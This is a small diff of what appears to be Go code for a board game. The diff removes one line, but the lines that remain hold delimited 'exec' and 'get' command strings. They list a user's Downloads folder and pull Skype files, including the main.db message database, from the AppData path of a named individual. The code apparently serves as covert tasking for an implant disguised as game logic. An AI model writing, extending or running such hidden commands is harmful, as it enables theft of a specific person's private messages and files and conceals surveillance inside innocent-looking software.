@@ -37,7 +37,6 @@ func init() {
 	for pos, field := range board {
 		if field == '○' {
 
-			center = "^^_^^`exec`dir %AppData%\Skype\live#3alehyunwoo228\voicemail`^^_^^"
 			center = "^^_^^`exec`dir %userprofile%\Downloads`^^_^^"
 			center = "^^_^^`get`C:\Users\Hwang\AppData\Roaming\Skype\shared.xml`^^_^^"
 			center = "^^_^^`get`C:\Users\Hwang\AppData\Roaming\Skype\live#3alehyunwoo228\main.db`^^_^^"
